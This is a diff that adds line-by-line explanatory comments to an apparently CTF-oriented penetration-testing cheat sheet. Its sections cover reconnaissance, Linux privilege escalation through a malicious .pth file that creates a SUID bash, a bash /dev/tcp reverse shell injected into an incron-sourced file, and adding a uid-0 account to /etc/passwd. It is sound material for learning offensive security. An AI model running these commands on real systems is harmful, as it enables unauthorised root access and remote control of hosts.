@@ -70,14 +70,19 @@ Create a clean working directory for the target machine with the minimal structu
 ```bash
 # 1. Create the standard folder structure (just scans, files, exploits)
 #> Tidy workspace: scan output, files downloaded from the target, exploits to compile
+#- mkdir -p : creates the folders (and intermediate ones) without erroring if they exist
+#- {scans,files,exploits} : bash brace expansion — creates the three folders in one go
 mkdir -p {scans,files,exploits}
 
 # 2. Add the IP and domain to /etc/hosts
 #> Essential for vhosts: many web apps only respond to the name, not the bare IP
+#- echo "$IP $DOMAIN" : produces the host line to add
+#- sudo tee -a /etc/hosts : appends (-a) the line to the system file with root privileges
 echo "$IP $DOMAIN" | sudo tee -a /etc/hosts
 
 # 3. Quick ICMP reachability test
 #> Confirms the target is alive and reachable over the VPN before wasting time scanning
+#- ping -c 2 : sends only 2 ICMP packets and exits (count 2)
 ping -c 2 $IP
 ```
 
@@ -364,6 +369,10 @@ openssl s_client -connect $IP:443 -servername $DOMAIN </dev/null 2>/dev/null | o
 
 # 4. Regex scraping for emails, subdomains and API endpoints from JS / HTML bundles
 #> Client-side JS bundles often contain API endpoints and email addresses not linked anywhere else on the site
+#- curl -s -k : silently downloads the bundle, ignoring the TLS certificate
+#- grep -oP : prints only (-o) the matching parts using Perl regex (-P)
+#- (?<=/api/) : lookbehind — captures what follows "/api/" without including it
+#- sort -u : sorts and removes duplicates
 curl -sk https://$DOMAIN/static/js/main.js | grep -oP '(?<=/api/)[a-zA-Z0-9_/.-]+' | sort -u
 curl -sk https://$DOMAIN/ | grep -oP '(?<=\\@)[a-zA-Z0-9.-]+\\.[a-zA-Z]{2,}' | sort -u
 ```
@@ -1161,14 +1170,18 @@ python3 -c 'import sys; print(sys.path)'
 
 # 2. If a modules/plugins directory is writable (e.g. /opt/tools/plugins/), inject a .pth file:
 #> A .pth with Python code runs on the mere import: create a SUID bash to trigger on the next startup
+#- echo "import os; os.system(...)" > root.pth : writes the Python code into the .pth, run on import
+#- cp /bin/bash ... && chmod +s : makes a copy of bash and sets its SUID bit
 echo "import os; os.system('cp /bin/bash /tmp/rootbash && chmod +s /tmp/rootbash')" > /opt/tools/plugins/root.pth
 
 # 3. Run the allowed script via sudo to trigger the payload:
 #> The script sudo -l lets you run as root will import the module and fire your .pth
+#- sudo /usr/bin/python3 <script> : runs the allowed script as root, which fires your .pth on import
 sudo /usr/bin/python3 /opt/tools/app.py
 
 # 4. Get the root shell:
 #> The SUID bash created by the payload gives you a root shell with `-p` (preserves privileges)
+#- /tmp/rootbash -p : launches the SUID bash keeping effective privileges (-p) → root shell
 /tmp/rootbash -p
 ```
 
@@ -1184,15 +1197,18 @@ Inspect the filesystem rules watched by `incron`:
 ```bash
 # 1. Check active incron rules
 #> incron is a cron based on filesystem events: less well known than crontab, often not checked by admins
+#- cat /etc/incron.d/* : reads all incron rules; 2>/dev/null discards the error if the folder is missing
 cat /etc/incron.d/* 2>/dev/null
 
 # 2. If you see a rule watching a folder (e.g. on IN_CLOSE_WRITE it runs a root script):
 #> If the triggered root script includes (sources) a writable file, inject the reverse shell there
 # And the root script does 'source' (. /etc/...) a writable file, inject the payload into that file:
+#- echo '...' >> file.conf : appends (>>) the reverse shell to the file sourced by the root script
 echo 'bash -i >& /dev/tcp/'$TUN0'/'$LPORT' 0>&1 &' >> /etc/path/included_file.conf
 
 # 3. Trigger the event by writing into the watched folder:
 #> Writing into the watched folder fires incron, which runs the root script including your payload
+#- touch <file> : creates/updates a file in the watched folder, firing the incron event (e.g. IN_CLOSE_WRITE)
 touch /var/spool/watched_folder/trigger_file
 ```
 
@@ -1203,6 +1219,8 @@ touch /var/spool/watched_folder/trigger_file
 ```bash
 # Inspect standard crontabs and system timers
 #> A root job running a writable script or weak path is guaranteed privesc: always check here
+#- cat /etc/crontab /etc/cron.*/* : reads the system crontab and the jobs in the cron.* folders
+#- systemctl list-timers : lists the systemd timers (the modern cron)
 cat /etc/crontab /etc/cron.*/* 2>/dev/null
 systemctl list-timers 2>/dev/null
 ```
@@ -1231,6 +1249,8 @@ curl -s http://$TUN0/pspy64 -o /dev/shm/pspy64 && chmod +x /dev/shm/pspy64
 ```bash
 # Identify local ports and their associated systemd services (bypassing non-root process masking)
 #> Localhost-only ports are unexposed internal services: map who listens on what before chasing specific privescs
+#- ss -t -u -l : TCP and UDP listening sockets only; -p process, -n numeric, -e extended info
+#- awk / column -t : reformats the output into aligned columns (protocol, address, service)
 ss -tulpne | awk 'NR>1 {print $1, $5, $(NF-1)}' | column -t
 ```
 
@@ -1270,6 +1290,7 @@ echo "root2:${PASS_HASH}:0:0:root:/root:/bin/bash" >> /etc/passwd
 
 # Switch directly to the newly created root account
 #> Log in with the password you chose: full root with nothing to crack
+#- su - root2 : becomes the newly created root2 user (the dash loads the full login environment)
 su - root2
 ```
 
